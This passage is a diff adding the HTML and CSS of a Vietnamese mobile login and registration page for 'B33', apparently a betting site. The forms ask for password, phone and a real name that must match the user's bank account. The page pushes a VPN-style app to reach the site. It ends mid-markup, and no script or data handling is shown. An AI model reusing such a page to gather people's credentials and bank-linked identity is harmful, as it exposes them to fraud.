@@ -1,0 +1,1210 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<title>B33</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+  * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    -webkit-tap-highlight-color: transparent;
+    -webkit-text-size-adjust: 100%;
+  }
+
+  html, body {
+    width: 100%;
+    min-height: 100vh;
+    overflow-x: hidden;
+    overscroll-behavior-x: none;
+    touch-action: pan-y;
+  }
+
+  button, a, input {
+    outline: none;
+    font-family: inherit;
+  }
+
+  button:focus, a:focus, input:focus {
+    outline: none;
+  }
+
+  input::-ms-reveal,
+  input::-ms-clear {
+    display: none !important;
+    width: 0;
+    height: 0;
+  }
+
+  body {
+    background-color: #ededed;
+    font-family: "Roboto", Arial, "Helvetica Neue", Helvetica, sans-serif;
+    display: flex;
+    justify-content: center;
+    min-height: 100vh;
+    color: #222;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .app-shell {
+    width: 100%;
+    max-width: 480px;
+    min-height: 100vh;
+    background: linear-gradient(180deg, #ffffff 0%, #ffffff 30%, #f4faf5 56%, #eaf5ec 100%);
+    position: relative;
+    display: flex;
+    flex-direction: column;
+    overflow-x: clip;
+    overscroll-behavior-x: none;
+    touch-action: pan-y;
+  }
+
+  .sticky-top {
+    position: sticky;
+    top: 0;
+    z-index: 20;
+    background: linear-gradient(180deg, #ffffff 0%, #ffffff 82%, #f6fbf7 100%);
+    touch-action: pan-y;
+  }
+
+  .top-header {
+    height: 54px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+    padding: 0 14px;
+  }
+
+  .back-btn {
+    position: absolute;
+    left: 10px;
+    top: 50%;
+    transform: translateY(-50%);
+    width: 34px;
+    height: 34px;
+    border: none;
+    background: transparent;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    color: #059d43;
+  }
+
+  .logo-img {
+    height: 42px;
+    width: auto;
+    object-fit: contain;
+    display: block;
+  }
+
+  .banner-wrap {
+    padding: 10px 22px 12px;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+  }
+
+  .banner-img {
+    width: 100%;
+    max-width: 432px;
+    height: auto;
+    display: block;
+    object-fit: contain;
+  }
+
+  .tab-bar {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+    padding: 14px 24px 14px;
+  }
+
+  .tab-btn {
+    height: 46px;
+    border: none;
+    border-radius: 999px;
+    background: transparent;
+    color: #111111;
+    font-size: 17.5px;
+    font-weight: 500;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    cursor: pointer;
+    transition: background 0.18s ease, color 0.18s ease;
+    letter-spacing: 0.15px;
+  }
+
+  .tab-btn.active {
+    background: #089f44;
+    color: #ffffff;
+    font-weight: 700;
+  }
+
+  .tab-btn svg {
+    flex-shrink: 0;
+  }
+
+  .form-area {
+    padding: 10px 24px 34px;
+    flex: 1;
+  }
+
+  .tab-panel {
+    display: none;
+  }
+
+  .tab-panel.active {
+    display: block;
+  }
+
+  .helper-label {
+    font-size: 14.5px;
+    color: #111111;
+    margin-bottom: 10px;
+    font-weight: 400;
+  }
+
+  .field-block {
+    margin-bottom: 14px;
+  }
+
+  .input-group {
+    position: relative;
+    background: #ffffff;
+    border: 1px solid #d5dbd7;
+    border-radius: 11px;
+    height: 46px;
+    display: flex;
+    align-items: center;
+    padding: 0 13px;
+    transition: border-color 0.18s ease;
+  }
+
+  .input-group:focus-within {
+    border-color: #089f44;
+  }
+
+  .field-block.has-error .input-group {
+    border-color: #ee0a24;
+  }
+
+  .error-msg {
+    display: none;
+    align-items: flex-start;
+    gap: 5px;
+    font-size: 13px;
+    font-weight: 400;
+    color: #ee0a24;
+    margin-top: 5px;
+    padding-left: 2px;
+    line-height: 1.35;
+  }
+
+  .error-msg svg {
+    flex-shrink: 0;
+    margin-top: 1px;
+  }
+
+  .field-block.has-error .error-msg {
+    display: flex;
+  }
+
+  .input-icon {
+    width: 26px;
+    height: 26px;
+    color: #8f8f8f;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-right: 9px;
+    flex-shrink: 0;
+  }
+
+  .required-star {
+    color: #ef3f35;
+    font-size: 15px;
+    margin-right: 2px;
+    font-weight: 500;
+    line-height: 1;
+    flex-shrink: 0;
+  }
+
+  .input-group input {
+    border: none;
+    background: transparent;
+    flex: 1;
+    min-width: 0;
+    height: 100%;
+    font-size: 16px;
+    font-weight: 400;
+    color: #222;
+    touch-action: pan-y;
+  }
+
+  .input-group input::placeholder {
+    color: #939393;
+    font-size: 15px;
+    font-weight: 400;
+  }
+
+  .input-action {
+    border: none;
+    background: transparent;
+    color: #c9ccca;
+    width: 26px;
+    height: 26px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    flex-shrink: 0;
+    margin-left: 8px;
+  }
+
+  .input-action.eye-green {
+    color: #069c42;
+  }
+
+  .clear-btn {
+    display: none;
+    border: none;
+    background: #9b9f9d;
+    color: #ffffff;
+    width: 20px;
+    height: 20px;
+    border-radius: 50%;
+    cursor: pointer;
+    flex-shrink: 0;
+    margin-left: 6px;
+    align-items: center;
+    justify-content: center;
+    padding: 0;
+  }
+
+  .clear-btn.show {
+    display: inline-flex;
+  }
+
+  .strength-row {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    margin: -1px 0 14px;
+    font-size: 13.5px;
+    color: #444;
+  }
+
+  .strength-bars {
+    display: flex;
+    gap: 8px;
+  }
+
+  .strength-bar {
+    width: 36px;
+    height: 6.5px;
+    border-radius: 99px;
+    background: #dfe3e0;
+    transition: background 0.2s ease;
+  }
+
+  .phone-prefix {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    padding-right: 12px;
+    margin-right: 8px;
+    flex-shrink: 0;
+    font-size: 14.5px;
+    color: #444;
+    font-weight: 400;
+  }
+
+  .flag-img {
+    width: 26px;
+    height: 18px;
+    object-fit: cover;
+    border-radius: 2px;
+    display: block;
+  }
+
+  .notice-img-wrap {
+    margin: -7px 0 12px;
+  }
+
+  .notice-img {
+    width: 78%;
+    max-width: 336px;
+    height: auto;
+    display: block;
+    object-fit: contain;
+  }
+
+  .checkbox-row {
+    display: flex;
+    align-items: flex-start;
+    gap: 9px;
+    margin: 22px 0 16px;
+    cursor: pointer;
+    user-select: none;
+  }
+
+  .checkbox-row.reg-check {
+    margin: 8px 0 17px;
+  }
+
+  .custom-check {
+    width: 20px;
+    height: 20px;
+    border-radius: 4px;
+    background: #12bf26;
+    border: 1px solid #12bf26;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+    margin-top: 1px;
+  }
+
+  .checkbox-row input {
+    display: none;
+  }
+
+  .checkbox-row input:not(:checked) + .custom-check {
+    background: #ffffff;
+    border-color: #c5ccc7;
+  }
+
+  .checkbox-row input:not(:checked) + .custom-check svg {
+    display: none;
+  }
+
+  .checkbox-text {
+    font-size: 14.5px;
+    line-height: 1.42;
+    color: #666;
+  }
+
+  .checkbox-text a {
+    color: #089f44;
+    text-decoration: none;
+    font-weight: 400;
+  }
+
+  .btn-primary {
+    width: 100%;
+    height: 48px;
+    border: 1px solid #ccf4cb;
+    border-radius: 10px;
+    background:
+      radial-gradient(ellipse 30% 130% at 11% 62%, rgba(164, 255, 134, 0.52) 0%, rgba(92, 224, 90, 0.16) 52%, transparent 76%),
+      radial-gradient(ellipse 26% 120% at 88% 58%, rgba(145, 255, 136, 0.48) 0%, rgba(76, 214, 82, 0.15) 54%, transparent 78%),
+      radial-gradient(ellipse 24% 85% at 45% 8%, rgba(168, 255, 152, 0.48) 0%, transparent 70%),
+      radial-gradient(ellipse 38% 85% at 62% 96%, rgba(154, 255, 138, 0.48) 0%, transparent 68%),
+      linear-gradient(180deg, #98ec98 0%, #3fb54f 15%, #0e7029 38%, #0a6322 62%, #47bd56 85%, #a4f2a1 100%);
+    color: #ffffff;
+    font-size: 18px;
+    font-weight: 700;
+    letter-spacing: 0.4px;
+    text-shadow: 0 1px 2px rgba(0, 62, 16, 0.35);
+    box-shadow: inset 0 0 11px 2px rgba(202, 255, 196, 0.72), 0 2px 6px rgba(10, 120, 42, 0.12);
+    cursor: pointer;
+    margin-bottom: 14px;
+  }
+
+  .btn-primary:disabled {
+    opacity: 0.75;
+    cursor: not-allowed;
+  }
+
+  .btn-orange {
+    width: 100%;
+    height: 52px;
+    border: none;
+    border-radius: 10px;
+    background: linear-gradient(180deg, #ff8f12 0%, #ff7a00 100%);
+    color: #ffffff;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    text-decoration: none;
+  }
+
+  .btn-orange-top {
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    font-size: 17px;
+    font-weight: 700;
+    line-height: 1.15;
+  }
+
+  .btn-orange-top img {
+    width: 24px;
+    height: 24px;
+    border-radius: 4px;
+    object-fit: cover;
+  }
+
+  .btn-orange-sub {
+    font-size: 11px;
+    font-weight: 700;
+    letter-spacing: 0.25px;
+    margin-top: 2px;
+  }
+
+  .divider {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 12px;
+    margin: 34px 0 18px;
+    font-size: 15px;
+    color: #222;
+    font-weight: 400;
+  }
+
+  .divider-ornament {
+    display: flex;
+    align-items: center;
+  }
+
+  .divider-line {
+    width: 58px;
+    height: 1px;
+    background: #1ca656;
+  }
+
+  .divider-diamond {
+    width: 7px;
+    height: 7px;
+    background: #0ba24b;
+    transform: rotate(45deg);
+    flex-shrink: 0;
+  }
+
+  .divider-diamond.small {
+    width: 4.5px;
+    height: 4.5px;
+    background: #1ca656;
+    margin: 0 3px;
+  }
+
+  .quick-face-wrap {
+    display: flex;
+    justify-content: center;
+    margin-bottom: 34px;
+  }
+
+  .quick-face-btn {
+    width: 56px;
+    height: 56px;
+    border-radius: 14px;
+    border: 1px solid #e6ece8;
+    border-bottom: 2.5px solid #049e42;
+    background: #ffffff;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    box-shadow: 0 4px 10px rgba(7, 169, 72, 0.1);
+    color: #059f43;
+  }
+
+  .quick-actions {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    align-items: start;
+    padding: 0 4px;
+  }
+
+  .quick-actions.two-cols {
+    display: flex;
+    justify-content: center;
+    gap: 72px;
+    margin-top: 28px;
+  }
+
+  .quick-item {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 8px;
+    text-decoration: none;
+    color: #222;
+    font-size: 13.5px;
+    font-weight: 400;
+    cursor: pointer;
+    text-align: center;
+  }
+
+  .quick-circle {
+    width: 48px;
+    height: 48px;
+    border-radius: 50%;
+    background: #089f43;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: #ffffff;
+  }
+
+  @keyframes spinLoader {
+    to { transform: rotate(360deg); }
+  }
+
+  .loading-overlay {
+    display: none;
+    position: fixed;
+    inset: 0;
+    background: rgba(0, 0, 0, 0.72);
+    z-index: 9999;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 14px;
+  }
+
+  .loading-overlay.active {
+    display: flex;
+  }
+
+  .spinner-ring {
+    width: 48px;
+    height: 48px;
+    border: 4px solid rgba(255, 255, 255, 0.25);
+    border-top-color: #089f44;
+    border-radius: 50%;
+    animation: spinLoader 0.8s linear infinite;
+  }
+
+  .loading-text {
+    color: #ffffff;
+    font-size: 15.5px;
+    font-weight: 600;
+    letter-spacing: 0.2px;
+  }
+</style>
+</head>
+<body>
+  <div class="app-shell">
+    <div class="sticky-top">
+      <header class="top-header">
+        <button class="back-btn" type="button" onclick="history.back()" aria-label="Quay lại">
+          <svg viewBox="0 0 24 24" width="24" height="24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="15 18 9 12 15 6"></polyline>
+          </svg>
+        </button>
+        <img src="2116466699380146178.avif" alt="B33" class="logo-img">
+      </header>
+
+      <div class="banner-wrap">
+        <img src="2123414827718344705.avif" alt="Nạp rút siêu tốc" class="banner-img">
+      </div>
+
+      <div class="tab-bar">
+        <button type="button" class="tab-btn active" data-tab="login">
+          <svg viewBox="4.5 1.5 15 21" width="19" height="21" fill="currentColor">
+            <path fill-rule="evenodd" clip-rule="evenodd" d="M5 4a2 2 0 0 1 2-2h10a2 2 0 0 1 2 2v16a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V4zm4.8 4.4L14.6 12l-4.8 3.6v-2.4H6.5v-2.4h3.3V8.4z"/>
+          </svg>
+          ĐĂNG NHẬP
+        </button>
+        <button type="button" class="tab-btn" data-tab="register">
+          <svg viewBox="2 3 21 18.5" width="22" height="21" fill="currentColor">
+            <path d="M9.5 11.5a4 4 0 1 0 0-8 4 4 0 0 0 0 8zM2.5 19.8c0-3.2 3.1-5.6 7-5.6 1.8 0 3.4.5 4.7 1.4v4.2H2.5zm14.9-6.3v2.7h-2.7v2.2h2.7v2.7h2.2v-2.7h2.7v-2.2h-2.7v-2.7h-2.2z"/>
+          </svg>
+          ĐĂNG KÝ
+        </button>
+      </div>
+    </div>
+
+    <main class="form-area">
+      <section class="tab-panel active" id="panel-login">
+        <form id="loginForm" novalidate onsubmit="handleLogin(event)">
+          <div class="helper-label">Chỉ hỗ trợ Tên tài khoản Đăng Nhập</div>
+
+          <div class="field-block" id="loginUserBlock">
+            <div class="input-group">
+              <span class="input-icon">
+                <svg viewBox="3 2 18 19" width="24" height="24" fill="currentColor">
+                  <circle cx="12" cy="7.2" r="4.6"/>
+                  <path d="M3.5 20.4c0-4.1 3.8-7 8.5-7s8.5 2.9 8.5 7v.6h-17v-.6z"/>
+                </svg>
+              </span>
+              <span class="required-star">*</span>
+              <input type="text" id="loginUser" placeholder="Nhập Tên tài khoản" onblur="validateField('loginUser', 'loginUserBlock')">
+              <button type="button" class="clear-btn" data-clear="loginUser" tabindex="-1" aria-label="Xóa">
+                <svg viewBox="0 0 12 12" width="10" height="10" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+                  <line x1="2.5" y1="2.5" x2="9.5" y2="9.5"/>
+                  <line x1="9.5" y1="2.5" x2="2.5" y2="9.5"/>
+                </svg>
+              </button>
+            </div>
+            <div class="error-msg">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="#ee0a24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="7" x2="12" y2="13" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.5" r="1.2" fill="#fff"/></svg>
+              <span>Tài khoản không được để trống</span>
+            </div>
+          </div>
+
+          <div class="field-block" id="loginPassBlock">
+            <div class="input-group">
+              <span class="input-icon">
+                <svg viewBox="3 1.5 18 21" width="23" height="23" fill="currentColor">
+                  <path fill-rule="evenodd" clip-rule="evenodd" d="M12 2.2a4.6 4.6 0 0 0-4.6 4.6V9.2H6a2 2 0 0 0-2 2v8.4a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-8.4a2 2 0 0 0-2-2h-1.4V6.8A4.6 4.6 0 0 0 12 2.2zm2.2 7V6.8a2.2 2.2 0 1 0-4.4 0V9.2h4.4zM12 13.3A1.65 1.65 0 0 0 11.2 16.39V18.1a0.8 0.8 0 0 0 1.6 0V16.39A1.65 1.65 0 0 0 12 13.3z"/>
+                </svg>
+              </span>
+              <span class="required-star">*</span>
+              <input type="password" id="loginPass" placeholder="Mật khẩu" onblur="validateField('loginPass', 'loginPassBlock')">
+              <button type="button" class="clear-btn" data-clear="loginPass" tabindex="-1" aria-label="Xóa">
+                <svg viewBox="0 0 12 12" width="10" height="10" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+                  <line x1="2.5" y1="2.5" x2="9.5" y2="9.5"/>
+                  <line x1="9.5" y1="2.5" x2="2.5" y2="9.5"/>
+                </svg>
+              </button>
+              <button type="button" class="input-action" data-toggle-pass="loginPass" tabindex="-1" aria-label="Hiện/ẩn mật khẩu">
+                <svg viewBox="0 0 24 24" width="23" height="23" fill="currentColor">
+                  <path d="M12 7c2.76 0 5 2.24 5 5 0 .65-.13 1.26-.36 1.83l2.92 2.92c1.51-1.26 2.7-2.89 3.43-4.75-1.73-4.39-6-7.5-11-7.5-1.4 0-2.74.25-3.98.7l2.16 2.16C10.74 7.13 11.35 7 12 7zM2 4.27l2.28 2.28.46.46C3.08 8.3 1.78 10.02 1 12c1.73 4.39 6 7.5 11 7.5 1.55 0 3.03-.3 4.38-.84l.42.42L19.73 22 21 20.73 3.27 3 2 4.27zM7.53 9.8l1.55 1.55c-.05.21-.08.43-.08.65 0 1.66 1.34 3 3 3 .22 0 .44-.03.65-.08l1.55 1.55c-.67.33-1.41.53-2.2.53-2.76 0-5-2.24-5-5 0-.79.2-1.53.53-2.2zm4.31-.78l3.15 3.15.02-.16c0-1.66-1.34-3-3-3l-.17.01z"/>
+                </svg>
+              </button>
+            </div>
+            <div class="error-msg">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="#ee0a24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="7" x2="12" y2="13" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.5" r="1.2" fill="#fff"/></svg>
+              <span>Mật khẩu không được để trống</span>
+            </div>
+          </div>
+
+          <label class="checkbox-row">
+            <input type="checkbox" id="rememberCheck" checked>
+            <span class="custom-check">
+              <svg viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round">
+                <polyline points="20 6 9 17 4 12"></polyline>
+              </svg>
+            </span>
+            <span class="checkbox-text">Ghi nhớ tài khoản mật khẩu</span>
+          </label>
+
+          <button type="submit" class="btn-primary" id="btnLoginSubmit">ĐĂNG NHẬP</button>
+
+          <a href="https://1.1.1.1/" target="_blank" rel="noopener" class="btn-orange">
+            <span class="btn-orange-top">
+              <img src="img_dlzc_app_s2.png" alt="1.1.1.1">
+              Tải 1.1.1.1
+            </span>
+            <span class="btn-orange-sub">TẢI 1.1.1.1 ĐỂ TRUY CẬP B33.COM</span>
+          </a>
+
+          <div class="divider">
+            <span class="divider-ornament">
+              <span class="divider-line"></span>
+              <span class="divider-diamond small"></span>
+              <span class="divider-diamond"></span>
+            </span>
+            <span>Đăng Nhập Nhanh</span>
+            <span class="divider-ornament">
+              <span class="divider-diamond"></span>
+              <span class="divider-diamond small"></span>
+              <span class="divider-line"></span>
+            </span>
+          </div>
+
+          <div class="quick-face-wrap">
+            <button type="button" class="quick-face-btn" onclick="handleQuickLogin()" aria-label="Đăng nhập nhanh">
+              <svg viewBox="0 0 24 24" width="30" height="30" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+                <path d="M4 8.5V6a2 2 0 0 1 2-2h2.5"></path>
+                <path d="M4 15.5V18a2 2 0 0 0 2 2h2.5"></path>
+                <path d="M15.5 4H18a2 2 0 0 1 2 2v2.5"></path>
+                <path d="M15.5 20H18a2 2 0 0 0 2-2v-2.5"></path>
+                <line x1="9" y1="9.5" x2="9" y2="11"></line>
+                <line x1="15" y1="9.5" x2="15" y2="11"></line>
+                <path d="M9.2 14.8c.7.9 1.7 1.3 2.8 1.3s2.1-.4 2.8-1.3"></path>
+              </svg>
+            </button>
+          </div>
+
+          <div class="quick-actions">
+            <a href="#" class="quick-item">
+              <span class="quick-circle">
+                <svg viewBox="0 0 24 24" width="27" height="27" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M7.5 10V7.5a4.5 4.5 0 0 1 9 0V10"></path>
+                  <path d="M13 19.5H6a2 2 0 0 1-2-2V12a2 2 0 0 1 2-2h12a2 2 0 0 1 2 2v1"></path>
+                  <circle cx="8" cy="14.8" r="0.9" fill="currentColor" stroke="none"></circle>
+                  <circle cx="11" cy="14.8" r="0.9" fill="currentColor" stroke="none"></circle>
+                  <circle cx="14" cy="14.8" r="0.9" fill="currentColor" stroke="none"></circle>
+                  <path d="M16.8 15.8a1.9 1.9 0 0 1 3.7.6c0 1.2-1.8 1.5-1.8 2.6" stroke-width="1.8"></path>
+                  <circle cx="18.7" cy="21" r="0.7" fill="currentColor" stroke="none"></circle>
+                </svg>
+              </span>
+              <span>Quên Mật Khẩu</span>
+            </a>
+
+            <a href="#" class="quick-item">
+              <span class="quick-circle">
+                <svg viewBox="0 0 24 24" width="27" height="27" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M4.5 13v-1a7.5 7.5 0 0 1 15 0v1"></path>
+                  <rect x="3" y="12" width="3.5" height="6" rx="1.6"></rect>
+                  <rect x="17.5" y="12" width="3.5" height="6" rx="1.6"></rect>
+                  <path d="M19.2 18a3.2 3.2 0 0 1-3.2 2.8h-2.5"></path>
+                </svg>
+              </span>
+              <span>Liên Hệ CSKH</span>
+            </a>
+
+            <a href="#" class="quick-item">
+              <span class="quick-circle">
+                <svg viewBox="0 0 24 24" width="27" height="27" fill="none" stroke="currentColor" stroke-width="2">
+                  <circle cx="12" cy="12" r="9.2"></circle>
+                  <polygon points="10 8.3 16.2 12 10 15.7" fill="currentColor" stroke="none"></polygon>
+                </svg>
+              </span>
+              <span>Chơi Thử</span>
+            </a>
+          </div>
+        </form>
+      </section>
+
+      <section class="tab-panel" id="panel-register">
+        <form id="registerForm" novalidate onsubmit="handleRegister(event)">
+          <div class="helper-label">Chỉ hỗ trợ Tên tài khoản Đăng Ký</div>
+
+          <div class="field-block" id="regUserBlock">
+            <div class="input-group">
+              <span class="input-icon">
+                <svg viewBox="3 2 18 19" width="24" height="24" fill="currentColor">
+                  <circle cx="12" cy="7.2" r="4.6"/>
+                  <path d="M3.5 20.4c0-4.1 3.8-7 8.5-7s8.5 2.9 8.5 7v.6h-17v-.6z"/>
+                </svg>
+              </span>
+              <span class="required-star">*</span>
+              <input type="text" id="regUser" placeholder="Nhập Tên tài khoản" onblur="validateField('regUser', 'regUserBlock')">
+              <button type="button" class="clear-btn" data-clear="regUser" tabindex="-1" aria-label="Xóa">
+                <svg viewBox="0 0 12 12" width="10" height="10" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+                  <line x1="2.5" y1="2.5" x2="9.5" y2="9.5"/>
+                  <line x1="9.5" y1="2.5" x2="2.5" y2="9.5"/>
+                </svg>
+              </button>
+            </div>
+            <div class="error-msg">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="#ee0a24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="7" x2="12" y2="13" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.5" r="1.2" fill="#fff"/></svg>
+              <span>Tài khoản không được để trống</span>
+            </div>
+          </div>
+
+          <div class="field-block" id="regPassBlock">
+            <div class="input-group">
+              <span class="input-icon">
+                <svg viewBox="3 1.5 18 21" width="23" height="23" fill="currentColor">
+                  <path fill-rule="evenodd" clip-rule="evenodd" d="M12 2.2a4.6 4.6 0 0 0-4.6 4.6V9.2H6a2 2 0 0 0-2 2v8.4a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2v-8.4a2 2 0 0 0-2-2h-1.4V6.8A4.6 4.6 0 0 0 12 2.2zm2.2 7V6.8a2.2 2.2 0 1 0-4.4 0V9.2h4.4zM12 13.3A1.65 1.65 0 0 0 11.2 16.39V18.1a0.8 0.8 0 0 0 1.6 0V16.39A1.65 1.65 0 0 0 12 13.3z"/>
+                </svg>
+              </span>
+              <span class="required-star">*</span>
+              <input type="text" id="regPass" placeholder="Nhập mật khẩu" onblur="validateField('regPass', 'regPassBlock')">
+              <button type="button" class="clear-btn" data-clear="regPass" tabindex="-1" aria-label="Xóa">
+                <svg viewBox="0 0 12 12" width="10" height="10" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+                  <line x1="2.5" y1="2.5" x2="9.5" y2="9.5"/>
+                  <line x1="9.5" y1="2.5" x2="2.5" y2="9.5"/>
+                </svg>
+              </button>
+              <button type="button" class="input-action eye-green" data-toggle-pass="regPass" tabindex="-1" aria-label="Hiện/ẩn mật khẩu">
+                <svg viewBox="0 0 24 24" width="23" height="23" fill="currentColor">
+                  <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>
+                </svg>
+              </button>
+            </div>
+            <div class="error-msg">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="#ee0a24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="7" x2="12" y2="13" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.5" r="1.2" fill="#fff"/></svg>
+              <span>Mật khẩu không được để trống</span>
+            </div>
+          </div>
+
+          <div class="strength-row">
+            <span>Độ mạ...</span>
+            <div class="strength-bars" id="strengthBars">
+              <span class="strength-bar"></span>
+              <span class="strength-bar"></span>
+              <span class="strength-bar"></span>
+              <span class="strength-bar"></span>
+            </div>
+          </div>
+
+          <div class="field-block" id="regPhoneBlock">
+            <div class="input-group">
+              <div class="phone-prefix">
+                <img src="Vietnam.png" alt="VN" class="flag-img">
+                <span>+84</span>
+              </div>
+              <span class="required-star">*</span>
+              <input type="tel" id="regPhone" placeholder="Nhập SĐT" onblur="validateField('regPhone', 'regPhoneBlock')">
+              <button type="button" class="clear-btn" data-clear="regPhone" tabindex="-1" aria-label="Xóa">
+                <svg viewBox="0 0 12 12" width="10" height="10" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+                  <line x1="2.5" y1="2.5" x2="9.5" y2="9.5"/>
+                  <line x1="9.5" y1="2.5" x2="2.5" y2="9.5"/>
+                </svg>
+              </button>
+            </div>
+            <div class="error-msg">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="#ee0a24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="7" x2="12" y2="13" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.5" r="1.2" fill="#fff"/></svg>
+              <span>Số điện thoại không được để trống</span>
+            </div>
+          </div>
+
+          <div class="field-block" id="regFullnameBlock">
+            <div class="input-group">
+              <span class="input-icon">
+                <svg viewBox="1 3.5 22 17" width="25" height="22" fill="currentColor">
+                  <circle cx="7.4" cy="8.5" r="3.1"/>
+                  <path d="M2 18.2c0-2.9 2.4-4.9 5.4-4.9s5.4 2 5.4 4.9v.7H2v-.7z"/>
+                  <rect x="14.2" y="7.2" width="8.3" height="2" rx="1"/>
+                  <rect x="14.2" y="11.5" width="8.3" height="2" rx="1"/>
+                  <rect x="14.2" y="15.8" width="6.2" height="2" rx="1"/>
+                </svg>
+              </span>
+              <span class="required-star">*</span>
+              <input type="text" id="regFullname" placeholder="Vui lòng nhập Họ và Tên thật của bạn" oninput="this.value = this.value.toUpperCase()" onblur="validateField('regFullname', 'regFullnameBlock')">
+              <button type="button" class="clear-btn" data-clear="regFullname" tabindex="-1" aria-label="Xóa">
+                <svg viewBox="0 0 12 12" width="10" height="10" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round">
+                  <line x1="2.5" y1="2.5" x2="9.5" y2="9.5"/>
+                  <line x1="9.5" y1="2.5" x2="2.5" y2="9.5"/>
+                </svg>
+              </button>
+            </div>
+            <div class="error-msg">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="#ee0a24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="7" x2="12" y2="13" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/><circle cx="12" cy="16.5" r="1.2" fill="#fff"/></svg>
+              <span>Họ tên không được để trống</span>
+            </div>
+          </div>
+
+          <div class="notice-img-wrap">
+            <img src="apng_dlzc_tsy_vi.avif" alt="Họ tên phải đúng với tài khoản ngân hàng để rút tiền!" class="notice-img">
+          </div>
+
+          <label class="checkbox-row reg-check">
+            <input type="checkbox" id="agreeCheck" checked>
+            <span class="custom-check">
+              <svg viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="#fff" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round">
+                <polyline points="20 6 9 17 4 12"></polyline>
+              </svg>
+            </span>
+            <span class="checkbox-text">Tôi trên 18 tuổi, đã đọc và đồng ý với <a href="#" onclick="event.stopPropagation()">《Thỏa thuận đăng ký người dùng》</a></span>
+          </label>
+
+          <button type="submit" class="btn-primary" id="btnRegisterSubmit">ĐĂNG KÝ</button>
+
+          <a href="https://1.1.1.1/" target="_blank" rel="noopener" class="btn-orange">
+            <span class="btn-orange-top">
+              <img src="img_dlzc_app_s2.png" alt="1.1.1.1">
+              Tải 1.1.1.1
+            </span>
+            <span class="btn-orange-sub">TẢI 1.1.1.1 ĐỂ TRUY CẬP B33.COM</span>
+          </a>
+
+          <div class="quick-actions two-cols">
+            <a href="#" class="quick-item">
+              <span class="quick-circle">
+                <svg viewBox="0 0 24 24" width="27" height="27" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M4.5 13v-1a7.5 7.5 0 0 1 15 0v1"></path>
+                  <rect x="3" y="12" width="3.5" height="6" rx="1.6"></rect>
